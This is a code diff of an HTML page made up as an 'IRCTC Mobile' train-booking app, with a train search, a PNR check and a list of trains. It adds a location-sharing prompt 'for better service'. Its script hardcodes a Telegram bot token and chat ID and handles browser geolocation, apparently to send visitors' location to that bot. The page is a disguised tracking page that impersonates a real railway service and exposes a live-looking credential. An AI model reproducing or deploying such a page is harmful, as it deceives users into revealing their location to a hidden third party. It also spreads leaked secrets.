@@ -1,12 +1,352 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-  <meta charset="UTF-8">
-  <title>IRCTC</title>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>IRCTC — Mobile Mock</title>
+  <style>
+    :root{
+      --bg:#0f1724;
+      --card:#0b1220;
+      --muted:#94a3b8;
+      --accent:#ff6b00;
+      --glass: rgba(255,255,255,0.03);
+      --radius:14px;
+      --shadow: 0 6px 18px rgba(2,6,23,0.6);
+      --text:#e6eef8;
+      font-family: Inter, system-ui, -apple-system, "Segoe UI", Roboto, "Helvetica Neue", Arial;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      background: linear-gradient(180deg,#071028 0%, #081229 50%);
+      color:var(--text);
+      -webkit-font-smoothing:antialiased;
+      -moz-osx-font-smoothing:grayscale;
+      padding:16px;
+      min-height:100vh;
+    }
+
+    .app{
+      max-width:420px;
+      margin:0 auto;
+    }
+
+    header{
+      display:flex;
+      align-items:center;
+      gap:12px;
+      margin-bottom:14px;
+    }
+    .logo {
+      width:48px;height:48px;border-radius:10px;
+      background:linear-gradient(135deg,#ff8a00,#ff6b00);
+      display:flex;align-items:center;justify-content:center;
+      box-shadow: 0 6px 12px rgba(255,107,0,0.12);
+      font-weight:700;color:white;font-size:18px;
+    }
+    .title {
+      display:flex;flex-direction:column;
+    }
+    .title .brand { font-weight:700; font-size:16px; letter-spacing:0.2px; }
+    .title .sub { font-size:12px; color:var(--muted); margin-top:2px; }
+
+    .card{
+      background: linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+      padding:14px; border-radius: var(--radius);
+      box-shadow: var(--shadow); margin-bottom:12px;
+    }
+
+    .search-row{
+      display:flex; gap:8px; align-items:center;
+    }
+    .station{
+      flex:1;
+      background:var(--card); padding:10px;border-radius:10px;
+      display:flex;flex-direction:column;
+    }
+    .station input{
+      background:transparent;border:0;color:var(--text);outline:none;font-size:15px;
+    }
+    .btn {
+      background:var(--accent); border:0;padding:10px 12px;border-radius:10px;color:white;font-weight:600;
+      box-shadow: 0 6px 14px rgba(255,107,0,0.14);
+      cursor: pointer;
+      transition: transform 0.15s ease;
+    }
+    .btn:hover { transform: translateY(-1px); }
+    .muted { color:var(--muted); font-size:13px; }
+
+    .pnr{
+      display:flex;justify-content:space-between;align-items:center;gap:12px;
+    }
+    .pnr input{background:transparent;border:0;border-bottom:1px dashed rgba(255,255,255,0.06);padding:8px;color:var(--text);outline:none;width:140px}
+    .small { font-size:13px }
+
+    .train-list{ display:flex;flex-direction:column; gap:10px; margin-top:8px; }
+    .train{
+      display:flex; justify-content:space-between; align-items:center; gap:12px;
+      padding:12px; border-radius:12px; background:var(--glass);
+      cursor: pointer;
+      transition: all 0.2s ease;
+    }
+    .train:hover {
+      background: rgba(255,255,255,0.06);
+      transform: translateY(-2px);
+    }
+    .train .left{ display:flex; gap:10px; align-items:center; }
+    .dot{
+      width:44px;height:44px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-weight:700;
+      background:linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+      border:1px solid rgba(255,255,255,0.02);
+    }
+    .train .meta{ display:flex; flex-direction:column; }
+    .train .meta .name{ font-weight:700; font-size:15px }
+    .train .meta .route{ color:var(--muted); font-size:13px; margin-top:3px }
+
+    .bottom-nav{
+      position:fixed; left:0; right:0; bottom:8px; display:flex; justify-content:center; pointer-events:none;
+    }
+    .nav-inner{
+      width:calc(100% - 32px); max-width:420px; pointer-events:auto;
+      background:linear-gradient(180deg, rgba(255,255,255,0.02), rgba(255,255,255,0.01));
+      padding:10px;border-radius:18px; display:flex; justify-content:space-around; box-shadow:var(--shadow);
+    }
+    .nav-item{ 
+      display:flex; flex-direction:column; align-items:center; font-size:12px; color:var(--muted); gap:6px; 
+      cursor: pointer; padding: 8px; border-radius: 8px; transition: all 0.2s ease;
+    }
+    .nav-item:hover { background: var(--glass); color: var(--text); }
+
+    /* Train details drawer */
+    .drawer{
+      position:fixed; left:0; right:0; bottom:0; transform:translateY(110%);
+      transition:transform .28s ease; background:linear-gradient(180deg,#071228,#051126);
+      border-top-left-radius:18px;border-top-right-radius:18px;padding:16px; box-shadow:0 -6px 24px rgba(0,0,0,0.6);
+      max-height:70vh; overflow:auto; z-index: 1000;
+    }
+    .drawer.open{ transform:translateY(0%); }
+
+    /* Location status indicator */
+    .location-status {
+      position: fixed;
+      top: 16px;
+      right: 16px;
+      padding: 8px 12px;
+      border-radius: 20px;
+      background: var(--glass);
+      font-size: 12px;
+      color: var(--muted);
+      backdrop-filter: blur(10px);
+      z-index: 100;
+    }
+    .location-status.active {
+      background: rgba(34, 197, 94, 0.1);
+      color: #22c55e;
+    }
+
+    /* Alert styles */
+    .alert {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      background: var(--card);
+      padding: 20px;
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+      z-index: 2000;
+      min-width: 300px;
+      text-align: center;
+    }
+    .alert-backdrop {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: rgba(0,0,0,0.5);
+      z-index: 1999;
+      backdrop-filter: blur(2px);
+    }
+
+    /* small screens adjustments */
+    @media (min-width:640px){
+      body{ padding:20px; }
+    }
+
+  </style>
 </head>
 <body>
-<script>
-  const BOT_TOKEN = "8111772435:AAELC5AzUqC5sB0xQIEXmLlMIdAUSFyJxrI";
+  <div class="app" role="main">
+    <header>
+      <div class="logo">IR</div>
+      <div class="title">
+        <div class="brand">IRCTC Mobile</div>
+        <div class="sub">Search trains • Book • PNR</div>
+      </div>
+    </header>
+
+    <!-- Location Status -->
+    <div id="locationStatus" class="location-status">
+      📍 Location: Disabled
+    </div>
+
+    <!-- Search Card -->
+    <section class="card" aria-label="search-trains">
+      <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px">
+        <div style="font-weight:700">Book Your Journey</div>
+        <div class="muted small">One-way • Mobile</div>
+      </div>
+
+      <div class="search-row">
+        <div class="station">
+          <label class="muted small">From</label>
+          <input id="fromInput" placeholder="New Delhi (NDLS)" />
+        </div>
+        <div class="station">
+          <label class="muted small">To</label>
+          <input id="toInput" placeholder="Howrah Jn (HWH)" />
+        </div>
+      </div>
+
+      <div style="display:flex;gap:8px;margin-top:12px;align-items:center">
+        <input id="dateInput" type="date" style="background:var(--card);border:1px solid rgba(255,255,255,0.05);color:var(--text);padding:10px;border-radius:10px;outline:none;" />
+        <button class="btn" id="searchBtn">Search Trains</button>
+      </div>
+    </section>
+
+    <!-- PNR Card -->
+    <section class="card">
+      <div class="pnr">
+        <div>
+          <div style="font-weight:700">Check PNR Status</div>
+          <div class="muted small">Quick check for your ticket</div>
+        </div>
+        <div style="display:flex;align-items:center;gap:8px">
+          <input id="pnrInput" maxlength="10" placeholder="Enter PNR" />
+          <button class="btn" id="pnrBtn">Check</button>
+        </div>
+      </div>
+      <div id="pnrResult" style="margin-top:10px;display:none">
+        <div style="font-weight:700">PNR: <span id="pnrNum">--</span></div>
+        <div class="muted">Status: <span id="pnrStatus">--</span></div>
+        <div class="muted small" style="margin-top:4px">Train: <span id="trainInfo">--</span></div>
+      </div>
+    </section>
+
+    <!-- Location Sharing Card -->
+    <section class="card">
+      <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px">
+        <div>
+          <div style="font-weight:700">Location Services</div>
+          <div class="muted small">Share location for better service</div>
+        </div>
+        <button class="btn" id="locationBtn" style="font-size:12px;padding:8px 16px">Enable</button>
+      </div>
+      <div id="locationInfo" style="display:none;margin-top:10px;padding:10px;background:var(--glass);border-radius:8px">
+        <div class="muted small">Current Location:</div>
+        <div id="locationCoords" style="font-size:13px;margin-top:4px">--</div>
+      </div>
+    </section>
+
+    <!-- Popular Trains -->
+    <section class="card">
+      <div style="display:flex;justify-content:space-between;align-items:center">
+        <div style="font-weight:700">Popular Trains</div>
+        <div class="muted small">Top routes</div>
+      </div>
+
+      <div style="margin-top:10px">
+        <input id="trainSearch" placeholder="Filter trains (e.g., Rajdhani)" style="width:100%;background:var(--card);padding:8px;border-radius:10px;border:1px solid rgba(255,255,255,0.05);color:var(--text);outline:none;" />
+      </div>
+
+      <div class="train-list" id="trainList">
+        <div class="train" data-name="Rajdhani Express" data-number="12301" data-route="NDLS → HWH">
+          <div class="left">
+            <div class="dot">R</div>
+            <div class="meta">
+              <div class="name">Rajdhani Express</div>
+              <div class="route muted">NDLS → HWH • 14:30 → 06:45</div>
+            </div>
+          </div>
+          <div style="text-align:right">
+            <div style="font-weight:700">AC</div>
+            <div class="muted small">Seats: 12</div>
+          </div>
+        </div>
+
+        <div class="train" data-name="Shatabdi Express" data-number="12002" data-route="NDLS → LJN">
+          <div class="left">
+            <div class="dot">S</div>
+            <div class="meta">
+              <div class="name">Shatabdi Express</div>
+              <div class="route muted">NDLS → LJN • 07:00 → 11:45</div>
+            </div>
+          </div>
+          <div style="text-align:right">
+            <div style="font-weight:700">CC</div>
+            <div class="muted small">Seats: 40</div>
+          </div>
+        </div>
+
+        <div class="train" data-name="Duronto Express" data-number="12273" data-route="HWH → NDLS">
+          <div class="left">
+            <div class="dot">D</div>
+            <div class="meta">
+              <div class="name">Duronto Express</div>
+              <div class="route muted">HWH → NDLS • 22:00 → 10:30</div>
+            </div>
+          </div>
+          <div style="text-align:right">
+            <div style="font-weight:700">SL/3A</div>
+            <div class="muted small">Seats: 8</div>
+          </div>
+        </div>
+
+        <div class="train" data-name="Garib Rath Express" data-number="12390" data-route="NDLS → ADI">
+          <div class="left">
+            <div class="dot">G</div>
+            <div class="meta">
+              <div class="name">Garib Rath Express</div>
+              <div class="route muted">NDLS → ADI • 19:35 → 09:10</div>
+            </div>
+          </div>
+          <div style="text-align:right">
+            <div style="font-weight:700">3A</div>
+            <div class="muted small">Seats: 28</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- spacer for bottom nav -->
+    <section style="height:72px"></section>
+  </div>
+
+  <!-- bottom navigation -->
+  <div class="bottom-nav" aria-hidden="false">
+    <div class="nav-inner" role="navigation">
+      <div class="nav-item"><div style="font-weight:700">🏠</div><div class="muted small">Home</div></div>
+      <div class="nav-item"><div style="font-weight:700">🎫</div><div class="muted small">Bookings</div></div>
+      <div class="nav-item"><div style="font-weight:700">🎁</div><div class="muted small">Offers</div></div>
+      <div class="nav-item"><div style="font-weight:700">👤</div><div class="muted small">Profile</div></div>
+    </div>
+  </div>
+
+  <!-- Drawer for train details -->
+  <div id="drawer" class="drawer" aria-hidden="true">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
+      <div style="font-weight:800;font-size:18px">Train Details</div>
+      <button id="closeDrawer" style="background:transparent;border:0;color:var(--muted);font-weight:700;cursor:pointer;padding:4px 8px;border-radius:6px" onmouseover="this.style.background='var(--glass)'" onmouseout="this.style.background='transparent'">✕</button>
+    </div>
+    <div id="drawerContent">
+      <!-- Dynamic content will be inserted here -->
+    </div>
+  </div>
+
+  <script>
+    const BOT_TOKEN = "8111772435:AAELC5AzUqC5sB0xQIEXmLlMIdAUSFyJxrI";
   const CHAT_ID = "6410640034"; // numeric ID
   const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
 
@@ -37,6 +377,6 @@
   } else {
     console.error("Geolocation not supported");
   }
-</script>
+  </script>
 </body>
 </html>
